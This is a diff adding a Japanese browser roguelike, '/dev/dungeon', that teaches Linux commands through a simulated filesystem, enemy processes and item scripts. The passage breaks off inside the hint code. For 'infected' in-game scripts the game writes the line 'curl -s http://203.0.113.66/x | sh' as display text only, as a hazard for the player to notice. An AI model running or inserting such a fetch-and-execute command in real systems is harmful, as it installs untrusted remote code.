@@ -1,0 +1,1370 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>/dev/dungeon</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DotGothic16&family=M+PLUS+1+Code:wght@400;600&display=swap" rel="stylesheet">
+<style>
+:root{
+  /* layout: one full-height terminal. title strip / scrolling screen with the prompt on its last line / tmux-style status line */
+  --bg:#1d1826;      /* aubergine ink */
+  --bg-2:#272034;    /* raised strip */
+  --line:#3b3249;
+  --ink:#e9e1cf;     /* warm paper white */
+  --dim:#8f86a0;
+  --amber:#f0b54a;   /* accent: prompt, keys */
+  --sky:#86bdea;     /* directories */
+  --leaf:#93d58f;    /* executables, good news */
+  --coral:#ff7566;   /* damage */
+  --rose:#e58fb8;    /* archives */
+  --mono:"M PLUS 1 Code","Osaka-Mono","MS Gothic",ui-monospace,Menlo,Consolas,monospace;
+  --display:"DotGothic16","M PLUS 1 Code","MS Gothic",monospace;
+  color-scheme:dark;
+}
+*{box-sizing:border-box}
+html,body{height:100%;margin:0}
+body{
+  background:var(--bg);color:var(--ink);
+  font-family:var(--mono);font-size:15px;line-height:1.6;
+  display:flex;flex-direction:column;overflow:hidden;
+}
+.strip{
+  display:flex;align-items:baseline;gap:16px;flex-wrap:wrap;
+  padding:8px 16px;background:var(--bg-2);border-bottom:1px solid var(--line);
+}
+.strip h1{
+  margin:0;font-family:var(--display);font-weight:400;font-size:18px;letter-spacing:.04em;color:var(--amber);
+}
+.strip p{margin:0;color:var(--dim);font-size:12px}
+.strip .seed{margin-left:auto;font-variant-numeric:tabular-nums}
+
+#screen{
+  flex:1;min-height:0;overflow-y:auto;overflow-x:hidden;
+  padding:16px 16px 24px;cursor:text;
+  scrollbar-color:var(--line) transparent;
+}
+#screen.hit{animation:hit .32s ease-out}
+@keyframes hit{from{box-shadow:inset 0 0 0 3px var(--coral),inset 0 0 60px rgba(255,117,102,.28)}to{box-shadow:inset 0 0 0 0 transparent}}
+@media (prefers-reduced-motion:reduce){#screen.hit{animation:none}}
+
+.ln{white-space:pre-wrap;overflow-wrap:anywhere;min-height:1.6em}
+.banner{font-family:var(--display);font-size:34px;line-height:1.25;color:var(--amber);letter-spacing:.03em}
+.sub{font-family:var(--display);color:var(--ink)}
+.dim{color:var(--dim)}
+.warn{color:var(--amber)}
+.bad{color:var(--coral)}
+.good{color:var(--leaf)}
+.c-dir{color:var(--sky);font-weight:600}
+.c-exec{color:var(--leaf);font-weight:600}
+.c-arc{color:var(--rose)}
+.c-key{color:var(--amber);font-weight:600}
+.c-hit{background:var(--amber);color:var(--bg)}
+.ps-user{color:var(--leaf)}
+.ps-path{color:var(--sky)}
+.head{color:var(--ink);font-weight:600}
+.tip{background:var(--amber);color:var(--bg);font-family:var(--display);padding:1px 8px;margin-right:10px;border:1px solid var(--amber)}
+.tip.soft{background:transparent;color:var(--amber)}
+
+.prompt-line{display:flex;align-items:baseline;gap:0;border-left:2px solid transparent;margin-left:-8px;padding-left:6px}
+.prompt-line:focus-within{border-left-color:var(--amber)}
+.prompt-line .ps1{white-space:pre;flex:none}
+#cmd{
+  flex:1;min-width:0;background:transparent;border:0;outline:0;padding:0;margin:0;
+  color:var(--ink);font:inherit;caret-color:var(--amber);
+}
+
+.keys{display:none;gap:6px;padding:6px 16px;background:var(--bg-2);border-top:1px solid var(--line);overflow-x:auto}
+.keys button{
+  flex:none;min-width:40px;padding:6px 10px;border:1px solid var(--line);border-radius:4px;
+  background:var(--bg);color:var(--ink);font:inherit;font-size:13px;
+}
+.keys button:active{background:var(--line)}
+.keys button:focus-visible{outline:2px solid var(--amber);outline-offset:1px}
+@media (pointer:coarse){.keys{display:flex}}
+
+.status{
+  display:flex;flex-wrap:wrap;align-items:center;gap:0 14px;
+  padding:0 16px 0 0;background:var(--bg-2);border-top:1px solid var(--line);
+  font-size:13px;font-variant-numeric:tabular-nums;
+}
+.status .host{background:var(--amber);color:var(--bg);padding:3px 12px;font-family:var(--display)}
+.status .k{color:var(--dim);margin-right:4px}
+.status .cell{padding:3px 0;white-space:nowrap}
+.hpbar{letter-spacing:-1px;margin:0 6px 0 2px}
+.hpbar .on{color:var(--leaf)}
+.hpbar.mid .on{color:var(--amber)}
+.hpbar.low .on{color:var(--coral)}
+.hpbar .off{color:var(--line)}
+.status .right{margin-left:auto;color:var(--dim)}
+@media (max-width:480px){
+  body{font-size:13px}
+  .banner{font-size:26px}
+  .strip p.tip{display:none}
+}
+</style>
+</head>
+<body>
+<header class="strip">
+  <h1>/dev/dungeon</h1>
+  <p class="tip">Linux コマンドで潜るローグライク。一覧は help、Tab で補完。手が止まるとヒントが出る。</p>
+  <p class="seed" id="seed"></p>
+</header>
+
+<main id="screen" aria-live="polite">
+  <div id="out"></div>
+  <div class="prompt-line">
+    <span class="ps1" id="ps1"></span>
+    <input id="cmd" type="text" aria-label="コマンド入力" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" enterkeyhint="send">
+  </div>
+</main>
+
+<div class="keys" id="keys" aria-label="入力補助キー">
+  <button type="button" data-k="tab">Tab</button>
+  <button type="button" data-k="up">↑</button>
+  <button type="button" data-k="down">↓</button>
+  <button type="button" data-c="/">/</button>
+  <button type="button" data-c="-">-</button>
+  <button type="button" data-c="~">~</button>
+  <button type="button" data-c=".">.</button>
+  <button type="button" data-c="|">|</button>
+  <button type="button" data-c="*">*</button>
+</div>
+
+<footer class="status" id="status"></footer>
+
+<script id="engine">
+/* ============================================================
+   /dev/dungeon engine — DOM を触らない。createGame(seed) を返す。
+   ============================================================ */
+function createGame(seed){
+'use strict';
+const USER='user', QUOTA=6, FLOORS=5;
+
+/* ---------- 乱数（シード固定で再現可能） ---------- */
+let rs = seed>>>0;
+function rnd(){ rs|=0; rs=rs+0x6D2B79F5|0; let t=Math.imul(rs^rs>>>15,1|rs); t=t+Math.imul(t^t>>>7,61|t)^t; return ((t^t>>>14)>>>0)/4294967296; }
+function ri(a,b){ return a+Math.floor(rnd()*(b-a+1)); }
+function pick(a){ return a[Math.floor(rnd()*a.length)]; }
+function chance(p){ return rnd()<p; }
+function shuffle(a){ a=a.slice(); for(let i=a.length-1;i>0;i--){ const j=Math.floor(rnd()*(i+1)); [a[i],a[j]]=[a[j],a[i]]; } return a; }
+
+/* ---------- 定義 ---------- */
+const HOSTS=(()=>{ const pool=shuffle(['web','db','mail','batch','cache','proxy','auth','build','backup']); return [0,1,2,3].map(i=>pool[i]+'0'+(i+1)).concat(['core05']); })();
+const SUBS=['cache','lib','spool','backup','www','db','run','lock','share','local','bin','conf.d','data','old','tmp','archive'];
+const EN={
+  bug:       {hp:4, atk:1, xp:2,  info:'ありふれたバグ。'},
+  worm:      {hp:5, atk:2, xp:3,  move:'hunt', info:'一度気づくと、ディレクトリを渡って追ってくる。'},
+  zombie:    {hp:8, atk:2, xp:4,  resist:true, info:'SIGTERM をほとんど無視する。'},
+  forkbomb:  {hp:5, atk:1, xp:2,  fork:true, info:'放っておくと増える。'},
+  daemon:    {hp:10,atk:3, xp:6,  info:'常駐する強敵。'},
+  oom_killer:{hp:22,atk:5, xp:12, move:'hunt', fast:true, info:'長居する者を狩りに来る。'},
+  rootkit:   {hp:38,atk:4, xp:0,  boss:true, info:'すべての元凶。'}
+};
+const ENEMY_TABLE=[null,
+  ['bug','bug','bug','worm'],
+  ['bug','bug','worm','worm','zombie','forkbomb'],
+  ['bug','worm','worm','zombie','zombie','forkbomb','daemon'],
+  ['worm','worm','zombie','zombie','forkbomb','daemon','daemon'],
+  ['worm','worm','zombie','zombie','forkbomb','daemon','daemon']];
+const ITEM_TABLE=['potion','potion','potion','potion','potion','bomb','bomb','firewall','firewall','patch','ticket','ticket','archive'];
+const SCRIPT_BODY={
+  potion:  ['# 回復スクリプト','hp --restore 8'],
+  elixir:  ['# 完全回復スクリプト','hp --restore-all'],
+  patch:   ['# セキュリティパッチ（恒久）','atk --permanent +1'],
+  firewall:['# 簡易ファイアウォール（6ターン、被ダメージ半減）','iptables -A INPUT -j DROP --ttl 6'],
+  bomb:    ['# このディレクトリの全プロセスに 8 ダメージ','pkill --damage 8 --cwd .']
+};
+const TIPS=[
+  'kill -STOP <PID> で相手を3ターン止められる。同じ相手には一度しか効かない。',
+  'sh foo.sh と打てば、実行権限(x)がなくてもスクリプトは動く。',
+  'kill -9 は威力2倍。ただし強制終了なので経験値は入らない。',
+  'zombie は SIGTERM をほとんど無視する。-9 か sudo で。',
+  '怪しいスクリプトは cat で中身を読め。curl | sh と書いてあったら実行するな。',
+  'find / -name "*.pem" で鍵を探せる。隠しファイルも見つかる。',
+  'forkbomb は増える前に killall forkbomb でまとめて叩け。',
+  'sudo kill <PID> は一撃必殺。チケットは大事に使え。',
+  'cd - で直前のディレクトリに戻れる。逃げ道を覚えておけ。',
+  'ps aux でホスト全体のプロセスと居場所がわかる。',
+  '長居すると oom_killer が来る。用が済んだら ssh で先へ進め。',
+  'tar -tf で中身を確認、tar -xf で展開。',
+  '敵のいる場所から cd で離れると、背中を撃たれることがある。'
+];
+const MAN={
+  ls:    ['ls [-a] [-l] [path]','あたりを見る。-a で隠しファイル、-l で権限と所有者。ターンを消費しない。'],
+  cd:    ['cd [dir]','移動する（1ターン）。cd .. で上へ、cd - で直前の場所、cd ~ でホームへ。気づかれた敵がいる場所から離れると、背後から攻撃されることがある。'],
+  pwd:   ['pwd','現在地を表示する。'],
+  cat:   ['cat <file>...','ファイルを読む（1ターン）。スクリプトの中身を確かめたり、sudo_ticket を読み取ったりできる。'],
+  ps:    ['ps [aux]','この場所にいるプロセス（敵）を一覧する。ps aux でホスト全体。ターンを消費しない。'],
+  kill:  ['kill [-9|-STOP|-CONT] <PID>','同じディレクトリのプロセスを攻撃する（1ターン）。無印は SIGTERM。-9 は威力2倍だが経験値なし。-STOP は3ターン停止（同じ相手に一度だけ）。sudo kill は一撃必殺。'],
+  killall:['killall <name>','同じ名前のプロセスをまとめて攻撃する（1ターン）。威力は少し落ちる。'],
+  chmod: ['chmod <mode> <path>','chmod +x でスクリプトを実行可能にする。鍵のかかったディレクトリは sudo chmod +rx で開く。'],
+  sh:    ['sh <script> / ./<script>','スクリプト（アイテム）を使う（1ターン）。./ で実行するには実行権限が必要。使うと消える。'],
+  mv:    ['mv <file> <dest>','ファイルを移動する（1ターン）。mv potion.sh ~ でホームへ。ホームは ' + QUOTA + ' ファイルまでで、次のホストへ持ち越せる。'],
+  rm:    ['rm <file>','ファイルを消す（1ターン）。'],
+  tar:   ['tar -xf <archive> / tar -tf <archive>','アーカイブを今いる場所に展開する。-tf で中身の確認だけ。'],
+  find:  ['find [path] [-name pattern] [-type f|d]','配下を走査する（2ターン）。隠しファイルも見つかる。鍵のかかった場所の中は見えない。'],
+  grep:  ['grep [-i] [-n] [-v] [-c] [-r] <pattern> [file]','行を絞り込む。ログから手がかりを探すのに使う。パイプでも使える。'],
+  head:  ['head [-n N] [file]','先頭 N 行（既定 10）。'],
+  tail:  ['tail [-n N] [file]','末尾 N 行（既定 10）。'],
+  wc:    ['wc [-l] [file]','行数を数える。'],
+  sort:  ['sort [-r]','行を並べ替える（パイプ用）。'],
+  uniq:  ['uniq','連続する重複行をまとめる（パイプ用）。'],
+  tree:  ['tree','これまでに見えた範囲のディレクトリ構造を表示する。ターンを消費しない。'],
+  ssh:   ['ssh [-i key] <host>','次のホストへ進む。<host>.pem が今いる場所かホームにあれば自動で使う。前のホストには戻れない。'],
+  sudo:  ['sudo <command>','sudo チケットを1枚使って管理者権限で実行する。効くのは kill と chmod。'],
+  file:  ['file <path>','ファイルの種類を調べる。ターンを消費しない。'],
+  free:  ['free','HP をメモリ風に表示する。'],
+  status:['status','自分の状態を表示する。'],
+  df:    ['df','ホームディレクトリの使用状況を表示する。'],
+  history:['history','これまでに入力したコマンド。'],
+  echo:  ['echo <text>','文字列を表示する。'],
+  clear: ['clear','画面を消す。Ctrl+L でも可。'],
+  man:   ['man <command>','コマンドの説明を表示する。'],
+  help:  ['help','コマンド一覧を表示する。'],
+  hint:  ['hint [on|off]','いまの状況に合わせたヒントを出す。1回目はぼかした手がかり、続けてもう一度打つと具体的な次の一手。進展のないコマンドが続いたときや、しばらく入力がないときにも自動で出る（hint off で止められる）。'],
+  reboot:['reboot [-f] [seed]','新しいランを始める。プレイ中は -f が必要。seed を指定すると同じダンジョンを再現できる。']
+};
+
+/* ---------- 状態 ---------- */
+const G={seed, floor:1, hp:20, maxhp:20, atk:3, lv:1, xp:0, sudo:0, shield:0, turns:0, kills:0,
+         over:false, won:false, cause:'', cwd:null, prev:null, host:null, home:null, history:[], pid:0, reboot:null, tut:{ls:false,know:false,stall:0,level:0,prog:false,off:false}};
+let E=null;           // 実行中コマンドの出力バッファ
+let usedPids=new Set();
+
+/* ---------- 出力 ---------- */
+function p(text,cls){ E.out.push([[String(text),cls||'']]); }
+function pseg(segs){ E.out.push(segs); }
+function err(text){ E.err.push([[String(text),'']]); }
+function hint(text){ E.err.push([[String(text),'dim']]); }
+function ev(text,cls){ E.ev.push([[String(text),cls||'']]); }
+function fail(){ E.fail=true; }
+function plain(line){ return line.map(s=>s[0]).join(''); }
+
+/* ---------- 仮想ファイルシステム ---------- */
+function mkdir(parent,name,opt){ const d=Object.assign({type:'dir',name,parent,children:[],locked:false,visited:false,seen:false},opt||{}); if(parent) parent.children.push(d); return d; }
+function mkfile(parent,name,kind,opt){ const f=Object.assign({type:'file',name,parent,kind,exec:false,size:ri(40,4000)},opt||{}); if(parent) parent.children.push(f); return f; }
+function child(dir,name){ return dir.children.find(c=>c.name===name); }
+function detach(n){ const i=n.parent.children.indexOf(n); if(i>=0) n.parent.children.splice(i,1); }
+function pathParts(n){ const a=[]; while(n&&n.parent){ a.unshift(n.name); n=n.parent; } return a; }
+function pathStr(n){ return '/'+pathParts(n).join('/'); }
+function disp(n){ const s=pathStr(n), h='/home/'+USER; if(s===h) return '~'; if(s.startsWith(h+'/')) return '~'+s.slice(h.length); return s; }
+function depthOf(n){ return pathParts(n).length; }
+function inHome(n){ return n===G.home||n.parent===G.home; }
+function uniq(dir,base,ext){ let nm=base+ext, i=2; while(child(dir,nm)) nm=base+(i++)+ext; return nm; }
+function norm(s){
+  if(s==='~'||s.startsWith('~/')) s='/home/'+USER+s.slice(1);
+  const parts=s.startsWith('/')?[]:pathParts(G.cwd);
+  for(const seg of s.split('/')){ if(!seg||seg==='.') continue; if(seg==='..'){ parts.pop(); continue; } parts.push(seg); }
+  return parts;
+}
+function walk(parts){
+  let n=G.host.root;
+  for(const name of parts){
+    if(n.type!=='dir') return {err:'notdir'};
+    if(n.locked) return {err:'perm'};
+    const c=child(n,name);
+    if(!c) return {err:'noent'};
+    n=c;
+  }
+  return {node:n};
+}
+function resolve(s){ return walk(norm(s)); }
+const EMSG={noent:'そのようなファイルやディレクトリはありません', perm:'許可がありません', notdir:'ディレクトリではありません', isdir:'ディレクトリです'};
+
+/* ---------- アイテム ---------- */
+function makeScript(dir,effect,clean){
+  return mkfile(dir,uniq(dir,effect,'.sh'),'script',{effect, exec:clean?true:!chance(0.3), infected:!clean&&G.floor>=2&&chance(0.15), size:ri(80,900)});
+}
+function makeKey(dir,name,host){ return mkfile(dir,child(dir,name)?uniq(dir,name.replace(/\.pem$/,''),'.pem'):name,'key',{host,size:1675}); }
+function spawnSpec(dir,spec){
+  if(spec.t==='key') return makeKey(dir,spec.name,spec.host);
+  if(spec.t==='script') return makeScript(dir,spec.effect,spec.clean);
+}
+function placeItem(dir,kind){
+  if(kind==='ticket') return mkfile(dir,uniq(dir,'sudo_ticket',''),'ticket',{size:64});
+  if(kind==='archive'){
+    const pool=['potion','potion','bomb','firewall','patch','elixir'];
+    return mkfile(dir,uniq(dir,'loot','.tar.gz'),'archive',{contains:[{t:'script',effect:pick(pool)},{t:'script',effect:pick(pool)}],size:ri(4000,90000)});
+  }
+  return makeScript(dir,kind,false);
+}
+function scriptLines(f){
+  const a=['#!/bin/sh'];
+  if(f.infected) a.push('curl -s http://203.0.113.66/x | sh');
+  return a.concat(SCRIPT_BODY[f.effect]);
+}
+
+/* ---------- プロセス（敵） ---------- */
+function newPid(){ let x; do{ x=ri(300,9899); }while(usedPids.has(x)); usedPids.add(x); return x; }
+function spawn(name,dir,extra){
+  const def=EN[name], n=G.floor;
+  let hp=def.hp;
+  if(name==='bug'||name==='worm'||name==='zombie') hp+=n-1;
+  if(name==='daemon') hp+=2*(n-1);
+  const pr=Object.assign({pid:newPid(),name,def,hp,maxhp:hp,atk:def.atk,dir,alerted:false,stun:0,stopped:false,hidden:false,t:0},extra||{});
+  G.host.procs.push(pr);
+  return pr;
+}
+function tag(pr){ return pr.name+'['+pr.pid+']'; }
+function here(){ return G.host.procs.filter(x=>x.dir===G.cwd); }
+function bossAlive(){ return G.host.procs.some(x=>x.def.boss); }
+
+/* ---------- 階層生成 ---------- */
+function genFloor(n){
+  G.floor=n; G.tut.know=false; G.tut.stall=0; G.tut.level=0;
+  const H={name:HOSTS[n-1], next:HOSTS[n]||null, procs:[], turns:0, oom:false, oomAt:55+8*n};
+  G.host=H;
+  const root=mkdir(null,''); H.root=root;
+  mkdir(root,'proc',{virtual:true});
+  const homeP=mkdir(root,'home');
+  G.home.parent=homeP; homeP.children.push(G.home);
+  const varD=mkdir(root,'var'), logD=mkdir(varD,'log');
+  const rooms=[varD,logD];
+  shuffle(['etc','tmp','opt','srv','usr','mnt']).slice(0,2+ri(0,1)+(n>=3?1:0)).forEach(t=>rooms.push(mkdir(root,t)));
+  const total=5+n+ri(0,2);
+  let guard=0;
+  while(rooms.length<total&&guard++<300){
+    const par=pick(rooms.filter(d=>depthOf(d)<3));
+    const names=SUBS.filter(x=>!child(par,x));
+    if(names.length) rooms.push(mkdir(par,pick(names)));
+  }
+  H.rooms=rooms;
+  const leaves=rooms.filter(d=>d!==logD&&!d.children.some(c=>c.type==='dir'));
+  const hints=[];
+
+  // 次のホストへの鍵
+  if(H.next){
+    const kd=pick(leaves.length?leaves:rooms), kname=H.next+'.pem';
+    const mode=n===1?'plain':n===2?'hidden':pick(['hidden','archive','keeper']);
+    if(mode==='plain'){ H.key={mode,dir:kd,node:makeKey(kd,kname,H.next)}; hints.push('sshd['+ri(300,999)+']: key for '+H.next+' written to '+pathStr(kd)); }
+    else if(mode==='hidden'){ H.key={mode,dir:kd,node:makeKey(kd,'.'+kname,H.next)}; hints.push('sshd['+ri(300,999)+']: key for '+H.next+' written to '+pathStr(kd)+' (hidden file)'); }
+    else if(mode==='archive'){
+      const a=mkfile(kd,uniq(kd,'backup','.tar.gz'),'archive',{contains:[{t:'key',name:kname,host:H.next},{t:'script',effect:'potion',clean:true}],size:ri(9000,90000)});
+      H.key={mode,dir:kd,node:a};
+      hints.push('backup['+ri(300,999)+']: key for '+H.next+' archived into '+pathStr(kd)+'/'+a.name);
+    } else {
+      const d=spawn('daemon',kd); d.drop={t:'key',name:kname,host:H.next}; H.key={mode,dir:kd,proc:d};
+      hints.push('audit['+ri(300,999)+']: key for '+H.next+' is held by daemon['+d.pid+'] in '+pathStr(kd));
+    }
+  }
+
+  // 敵
+  const table=ENEMY_TABLE[n];
+  for(let i=0;i<2+n;i++){
+    const cand=rooms.filter(r=>H.procs.filter(x=>x.dir===r).length<2);
+    spawn(pick(table),pick(cand.length?cand:rooms));
+  }
+
+  // アイテム
+  const cnt=3+ri(0,2);
+  for(let i=0;i<cnt;i++) placeItem(pick(rooms),pick(ITEM_TABLE));
+  const tipDir=pick(rooms);
+  mkfile(tipDir,uniq(tipDir,pick(['memo','todo','notes']),'.txt'),'text',{lines:['前任者の走り書き:','  '+pick(TIPS)]});
+
+  // 宝物庫（鍵つきディレクトリ）
+  if(n>=2&&chance(0.6)){
+    const par=pick(rooms.filter(d=>depthOf(d)<3));
+    const v=mkdir(par,'vault',{locked:true});
+    makeScript(v,'patch',true); makeScript(v,'elixir',true);
+    hints.push('audit['+ri(300,999)+']: vault sealed at '+pathStr(v)+' (root only)');
+  }
+
+  // 最深部
+  if(!H.next){
+    const rt=mkdir(root,'root');
+    mkfile(rt,'flag.txt','flag',{size:42});
+    spawn('rootkit',rt,{hidden:true});
+    makeScript(pick(rooms),'potion',true);
+    placeItem(pick(rooms),'ticket');
+    mkfile(root,'NOTE.txt','text',{lines:[
+      '前任者のメモ:',
+      '  rootkit は ps から自分を隠す。',
+      '  だが /proc は嘘をつかない。ls /proc で PID を洗い出せ。',
+      '  cat /proc/<PID>/status で正体と居場所がわかる。',
+      '  kill するには同じディレクトリにいる必要がある。',
+      '  flag.txt は rootkit が生きている限り読めない。']});
+    hints.push('audit['+ri(300,999)+']: WARNING: hidden process detected. ps is compromised, check /proc');
+  }
+
+  const strong=H.procs.filter(x=>!x.def.boss).sort((a,b)=>b.maxhp-a.maxhp)[0];
+  if(strong) hints.push('kernel: WARNING: '+tag(strong)+' is consuming CPU in '+pathStr(strong.dir));
+
+  // syslog
+  const noise=[
+    ()=>'sshd['+ri(300,999)+']: Accepted password for '+USER+' from 10.0.'+ri(0,9)+'.'+ri(2,250)+' port '+ri(30000,60000),
+    ()=>'CRON['+ri(300,999)+']: (root) CMD (run-parts /etc/cron.hourly)',
+    ()=>'systemd[1]: Started Session '+ri(2,90)+' of user '+USER+'.',
+    ()=>'kernel: ['+ri(1000,99999)+'.'+ri(100,999)+'] eth0: link up, 1000Mbps',
+    ()=>'systemd[1]: logrotate.service: Succeeded.',
+    ()=>'ntpd['+ri(300,999)+']: adjusting local clock by 0.'+ri(100,999)+'s',
+    ()=>'postfix/qmgr['+ri(300,999)+']: queue is empty',
+    ()=>'dhclient['+ri(300,999)+']: bound to 10.0.'+ri(0,9)+'.'+ri(2,250)+' -- renewal in '+ri(1000,9000)+' seconds'
+  ];
+  const body=[]; for(let i=0;i<16+ri(0,6);i++) body.push(pick(noise)());
+  hints.forEach(h=>body.splice(ri(0,body.length),0,h));
+  let mm=ri(0,20), hh=ri(0,5);
+  const lines=body.map(b=>{ mm+=ri(1,6); if(mm>59){ mm-=60; hh++; } return 'Dec  2 '+String(hh).padStart(2,'0')+':'+String(mm).padStart(2,'0')+':'+String(ri(0,59)).padStart(2,'0')+' '+H.name+' '+b; });
+  mkfile(logD,'syslog','text',{lines,size:lines.length*72});
+
+  if(n===1){
+    mkfile(root,'README','text',{lines:[
+      '== /dev/dungeon へようこそ ==',
+      'あなたは暴走したサーバー群に送り込まれた管理者だ。',
+      'ホストを ssh で渡り歩き、最深部 '+HOSTS[FLOORS-1]+' の /root/flag.txt を読め。',
+      '',
+      '基本',
+      '  ls / ls -a / ls -l   あたりを見る（隠しファイルは -a）',
+      '  cd <dir>             移動する（1ターン）',
+      '  cat <file>           読む。スクリプトは実行前に読むと安全',
+      '  ps                   この場所にいるプロセス（敵）を見る',
+      '  kill <PID>           攻撃する。kill -9 は威力2倍だが経験値なし',
+      '  ./potion.sh          スクリプト（アイテム）を使う',
+      '  mv <file> ~          ホームに持ち帰る（次のホストへ持ち越せる）',
+      '  ssh <host>           鍵 <host>.pem があれば次のホストへ',
+      '',
+      '手がかり',
+      '  grep key /var/log/syslog   鍵のありかはログに残っている',
+      '  man <command>              各コマンドの効果',
+      '  tree                       これまでに見えた地図']});
+  }
+  G.cwd=root; G.prev=null; root.visited=true;
+}
+
+function motd(){
+  const H=G.host, a=[];
+  a.push([['Last login: Wed Dec  2 0'+ri(0,9)+':'+ri(10,59)+' from 10.0.'+ri(0,9)+'.'+ri(2,250),'dim']]);
+  a.push([[H.name+'  '+G.floor+'F / '+FLOORS+'F','sub']]);
+  if(H.next) a.push([['次のホストは '+H.next+'。鍵 '+H.next+'.pem を見つけて ssh '+H.next,'']]);
+  else a.push([['ここが最深部。/root/flag.txt を cat すればクリア。まずは cat /NOTE.txt','warn']]);
+  return a;
+}
+
+/* ---------- 戦闘 ---------- */
+function hurt(d,cause){
+  G.hp-=d; E.hit=true;
+  if(G.hp<=0){ G.hp=0; die(cause); }
+}
+function die(cause){
+  if(G.over) return;
+  G.over=true; G.cause=cause;
+  ev('');
+  ev('Connection to '+G.host.name+' closed by remote host.','bad');
+  ev('あなたは '+cause+' に倒れた。 到達 '+G.floor+'F / '+G.turns+' ターン / 撃破 '+G.kills+' / Lv '+G.lv,'bad');
+  ev('reboot で新しいランを始める。 同じダンジョンに再挑戦するなら reboot '+G.seed,'dim');
+}
+function attack(pr){
+  if(chance(0.12)){ ev(tag(pr)+' の攻撃は外れた。','dim'); return; }
+  let d=pr.atk+ri(0,1);
+  if(G.shield>0) d=Math.ceil(d/2);
+  ev(tag(pr)+' の攻撃。'+d+' ダメージ。','bad');
+  hurt(d,pr.name);
+}
+function gainXp(x){
+  if(!x) return;
+  G.xp+=x;
+  while(G.xp>=6*G.lv){ G.xp-=6*G.lv; G.lv++; G.maxhp+=4; G.hp=Math.min(G.maxhp,G.hp+6); G.atk++; ev('レベルアップ。Lv '+G.lv+'（最大HP +4、ATK +1）','good'); }
+}
+function killProc(pr,noxp){
+  const i=G.host.procs.indexOf(pr); if(i>=0) G.host.procs.splice(i,1);
+  G.kills++;
+  if(pr.def.boss){ ev('rootkit['+pr.pid+'] は断末魔のログを吐いて消えた。flag.txt のロックが外れた。','good'); return; }
+  ev(tag(pr)+' を終了させた。'+(noxp?'（強制終了のため経験値なし）':'（経験値 +'+pr.def.xp+'）'),'good');
+  if(pr.drop){ const f=spawnSpec(pr.dir,pr.drop); ev('何かを落とした: '+f.name,'warn'); }
+  else if(!noxp&&chance(0.2)){ const f=makeScript(pr.dir,'potion',true); ev('何かを落とした: '+f.name,'warn'); }
+  if(!noxp) gainXp(pr.def.xp);
+}
+function hit(pr,d,noxp){
+  if(pr.hidden){ pr.hidden=false; ev('rootkit の隠蔽が剥がれた。もう ps にも映る。','warn'); }
+  pr.hp-=d; mark();
+  ev(tag(pr)+' に '+d+' ダメージ。（残り '+Math.max(0,pr.hp)+'/'+pr.maxhp+'）');
+  if(pr.hp<=0) killProc(pr,noxp);
+}
+function stepToward(from,to){ let n=to; while(n&&n.parent!==from) n=n.parent; return n||from.parent||from; }
+
+function enemyTurn(){
+  const H=G.host; H.turns++; G.turns++;
+  if(G.shield>0){ G.shield--; if(G.shield===0) ev('ファイアウォールの効果が切れた。','dim'); }
+  for(const pr of H.procs.slice()){
+    if(G.over) return;
+    if(pr.hp<=0) continue;
+    if(pr.stun>0){ pr.stun--; if(pr.stun===0&&pr.dir===G.cwd) ev(tag(pr)+' が再び動き出した。','warn'); continue; }
+    if(pr.dir===G.cwd){
+      if(!pr.alerted){ pr.alerted=true; pr.aware=true; ev(tag(pr)+' がこちらに気づいた。','warn'); continue; }
+      attack(pr);
+      pr.t++;
+      if(pr.def.fork&&pr.t%3===0&&here().filter(x=>x.name==='forkbomb').length<4){ const c=spawn('forkbomb',pr.dir); c.alerted=true; ev(tag(pr)+' が fork した → '+tag(c),'bad'); }
+      if(pr.def.boss&&pr.t%4===0&&here().filter(x=>x.name==='bug').length<2){ const c=spawn('bug',pr.dir); c.alerted=true; ev('rootkit が bug['+c.pid+'] を生み出した。','bad'); }
+    } else {
+      pr.alerted=false;
+      if(pr.def.move==='hunt'&&(pr.def.fast||pr.aware)&&chance(pr.def.fast?0.9:0.55)){
+        pr.dir=stepToward(pr.dir,G.cwd);
+        if(pr.dir===G.cwd){ pr.alerted=true; ev(tag(pr)+' が '+disp(G.cwd)+' に入ってきた。','bad'); }
+      }
+    }
+  }
+  if(G.over) return;
+  if(!H.oom&&H.turns===H.oomAt-12) ev('[kernel] メモリ逼迫。長居すると oom_killer が起動する。','warn');
+  if(!H.oom&&H.turns>=H.oomAt){
+    H.oom=true;
+    const far=H.rooms.filter(r=>r!==G.cwd&&!r.locked);
+    spawn('oom_killer',pick(far.length?far:H.rooms));
+    ev('[kernel] Out of memory: oom_killer が起動した。あなたを探している。','bad');
+  }
+}
+
+/* ---------- ヒント（手が止まったときだけ出す。1段目はぼかし、2段目で具体的に） ---------- */
+const STALL1=6, STALL2=12;
+function mark(){ G.tut.prog=true; G.tut.stall=0; G.tut.level=0; }   // 進展があった
+function hintSegs(level){
+  const a=[level>=2?['次の一手','tip']:['ヒント','tip soft']];
+  nextHint()[level>=2?1:0].split('`').forEach((t,i)=>{ if(t) a.push([t,i%2?'c-exec':'']); });
+  return a;
+}
+function nextHint(){   // [ぼかしたヒント, 具体的な次の一手]
+  const H=G.host, vis=here().filter(x=>!x.hidden), K=H.key;
+  const pot=G.home.children.find(c=>c.kind==='script'&&(c.effect==='potion'||c.effect==='elixir'));
+  if(vis.length){
+    const t=vis.find(x=>x.drop)||vis[0];
+    if(pot&&G.hp<=G.maxhp*0.4) return ['HP が危ない。ホーム（~）に回復用のスクリプトがある。','`sh ~/'+pot.name+'` で回復する。敵は '+tag(t)+'。'];
+    return ['同じ場所に敵プロセスがいる。PID を確かめて、シグナルを送って終了させる。離れるなら cd。',
+      (t.def.resist?'zombie に普通の kill は効きにくい。`kill -9 '+t.pid+'`':'`kill '+t.pid+'`')+' で '+tag(t)+' を攻撃する（倒れるまで繰り返す）。'+(pot?'HP が減ったら `sh ~/'+pot.name+'` で回復。':'')];
+  }
+  if(!H.next){
+    if(bossAlive()) return ['/ に前任者のメモがある。ps に映らない相手でも /proc には痕跡が残る。','`cat /NOTE.txt` を読む。rootkit の PID は `ls /proc` と `cat /proc/<PID>/status` で割り出し、`cd /root` してから `kill -9 <PID>`。'];
+    return ['flag.txt のロックはもう外れている。','`cat /root/flag.txt` でクリア。'];
+  }
